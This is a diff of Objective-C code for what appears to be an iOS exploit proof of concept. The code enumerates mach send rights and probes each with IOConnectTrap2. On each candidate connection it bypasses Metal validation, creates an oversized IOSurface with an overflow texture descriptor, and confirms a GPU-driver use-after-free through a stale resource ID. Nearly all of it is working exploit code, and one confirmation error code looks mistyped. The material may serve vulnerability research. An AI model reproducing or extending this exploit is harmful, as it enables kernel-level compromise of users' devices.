@@ -3566,41 +3566,42 @@ NSString *ModSurfaceTrap(void) {
 //
 // SAFETY: expected to panic.  Everything is logged to Documents/jpeguaf.log.
 
-static io_connect_t gpu_find_resource_conn(void) {
+// Collect EVERY mach send right whose trap2(sel=3, id=1) is not 0xe00002c2,
+// together with what id=2 answers.  Guessing a signature has now failed twice:
+//   run 1 accepted any port not in three excluded codes, and picked one where
+//          set_resource_purgeable returns kr=0 for EVERY id (baseline 128/128)
+//   run 2 required id=1 kr=0 AND id=2 0xe00002c2, and found nothing at all
+// so the honest approach is to enumerate the candidates with their codes and
+// try the UAF on each of them.
+static NSArray *gpu_candidate_conns(void) {
+    NSMutableArray *cands = [NSMutableArray array];
     IOConnectTrap2_fn t2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
                                                     "IOConnectTrap2");
-    if (!t2) return MACH_PORT_NULL;
+    if (!t2) return cands;
     mach_port_name_array_t names = NULL;
     mach_port_type_array_t types = NULL;
     mach_msg_type_number_t ncnt = 0, tcnt = 0;
     if (mach_port_names(mach_task_self(), &names, &ncnt, &types, &tcnt)
-        != KERN_SUCCESS) return MACH_PORT_NULL;
-    io_connect_t found = MACH_PORT_NULL;
-    for (mach_msg_type_number_t i = 0; i < ncnt && found == MACH_PORT_NULL; i++) {
+        != KERN_SUCCESS) return cands;
+    for (mach_msg_type_number_t i = 0; i < ncnt; i++) {
         if (!(types[i] & MACH_PORT_TYPE_SEND)) continue;
         mach_port_name_t p = names[i];
         if (p < 0x100 || p > 0xFFFF) continue;
-        // The measured distribution across 150 send rights is 149 ports
-        // answering 0xe00002c2 (resource not found) and exactly ONE answering
-        // kr=0.  Accepting "not one of three excluded codes" is too loose: the
-        // first UAF run picked a port on which set_resource_purgeable returns
-        // kr=0 for EVERY id, which is why its baseline read 128 of 128 instead
-        // of the expected 1 of 128.  Require the discriminating signature:
-        // id=1 answers kr=0 and id=2 answers 0xe00002c2.
         kern_return_t k1 = t2((io_connect_t)p, 3, 1, 0);
         if (k1 == (kern_return_t)0xe00002c2) continue;
         kern_return_t k2 = t2((io_connect_t)p, 3, 2, 0);
-        if (k2 != (kern_return_t)0xe00002c2) continue;
+        kern_return_t k5 = t2((io_connect_t)p, 3, 5, 0);
+        [cands addObject:@{ @"port": @(p),
+                            @"k1": @(k1), @"k2": @(k2), @"k5": @(k5) }];
         jpegUAFFlog([NSString stringWithFormat:
-                    @"[find-conn] resource conn=0x%x (id1=%#x id2=%#x)",
-                    p, k1, k2]);
-        found = (io_connect_t)p;
+                    @"[candidate] port=0x%x id1=%#x id2=%#x id5=%#x",
+                    p, k1, k2, k5]);
     }
     vm_deallocate(mach_task_self(), (vm_address_t)names,
                   ncnt * sizeof(mach_port_name_t));
     vm_deallocate(mach_task_self(), (vm_address_t)types,
                   tcnt * sizeof(mach_port_type_t));
-    return found;
+    return cands;
 }
 
 // SIGABRT escape: abort() in Metal's validation path is a noreturn call, so the
@@ -3668,16 +3669,23 @@ NSString *ModGPUUAF(void) {
 
     gpu_bypass_validation();
 
-    io_connect_t conn = gpu_find_resource_conn();
-    if (conn == MACH_PORT_NULL) {
-        [out appendString:@"GPU resource connection not found\n"];
-        jpegUAFFlog(@"[!] no resource conn");
+    NSArray *cands = gpu_candidate_conns();
+    jpegUAFFlog([NSString stringWithFormat:@"[+] %u candidate connection(s)",
+                 (unsigned)cands.count]);
+    [out appendFormat:@"%u candidate connection(s)\n", (unsigned)cands.count];
+    if (!cands.count) {
+        [out appendString:@"no candidate connection\n"];
         return out;
     }
-    jpegUAFFlog([NSString stringWithFormat:@"[+] resource conn=0x%x", conn]);
-    [out appendFormat:@"resource conn=0x%x\n", conn];
 
-    // baseline: every ID 1..128 must answer 0xe00002c2
+    for (NSDictionary *cd in cands) {
+    io_connect_t conn = (io_connect_t)[cd[@"port"] unsignedIntValue];
+    jpegUAFFlog([NSString stringWithFormat:@"[+] trying conn=0x%x", conn]);
+    [out appendFormat:@"conn=0x%x: id1=%#x id2=%#x id5=%#x\n", conn,
+        [cd[@"k1"] unsignedIntValue], [cd[@"k2"] unsignedIntValue],
+        [cd[@"k5"] unsignedIntValue]);
+
+    // baseline: how many of IDs 1..128 do NOT answer 0xe00002c2?
     int baselineOdd = 0;
     for (uint32_t id = 1; id <= 128; id++) {
         kern_return_t kr = t2(conn, 3, id, 0);
@@ -3689,7 +3697,15 @@ NSString *ModGPUUAF(void) {
     }
     jpegUAFFlog([NSString stringWithFormat:@"[baseline] odd=%d of 128",
                  baselineOdd]);
-    [out appendFormat:@"baseline: %d of 128 IDs not 0xe00002c2\n", baselineOdd];
+    [out appendFormat:@"  baseline: %d of 128 IDs not 0xe00002c2\n", baselineOdd];
+    if (baselineOdd > 8) {
+        // This connection answers set_resource_purgeable for almost every ID,
+        // which is not the documented GPU resource behaviour.  The PoC's oracle
+        // needs a connection where exactly one ID differs.
+        jpegUAFFlog(@"  skipping: baseline not discriminating");
+        [out appendString:@"  skipping - baseline not discriminating\n"];
+        continue;
+    }
 
     // plant the UAF: 1 x 65535 IOSurface + overflow texture descriptor
     uint32_t stale = 0;
@@ -3702,7 +3718,7 @@ NSString *ModGPUUAF(void) {
     IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
     if (!surf) {
         [out appendString:@"IOSurfaceCreate(1x65535) failed\n"];
-        return out;
+        continue;
     }
     jpegUAFFlog([NSString stringWithFormat:
                 @"[uaf] surface %lux%lu",
@@ -3742,7 +3758,7 @@ NSString *ModGPUUAF(void) {
     if (!stale) {
         [out appendString:@"no stale ID - create_resource_iosurface did not fire\n"];
         jpegUAFFlog(@"[!] no stale ID");
-        return out;
+        continue;
     }
     [out appendFormat:@"STALE ID = %u\n", stale];
 
@@ -3765,8 +3781,12 @@ NSString *ModGPUUAF(void) {
                 @"[confirm] set_resource_purgeable(%u) -> kr=%#x", stale, ckr]);
     [out appendFormat:@"confirm: set_resource_purgeable(%u) -> kr=%#x\n",
         stale, ckr];
-    if (ckr == (kern_return_t)0xe0002be)
+    if (ckr == (kern_return_t)0xe0002be) {
         [out appendString:@"*** UAF CONFIRMED: stale entry processed ***\n"];
+        jpegUAFFlog(@"*** UAF CONFIRMED ***");
+        break;
+    }
+    }   // next candidate connection
     [out appendFormat:@"log: %@\n", jpegUAFFile()];
     return out;
 }
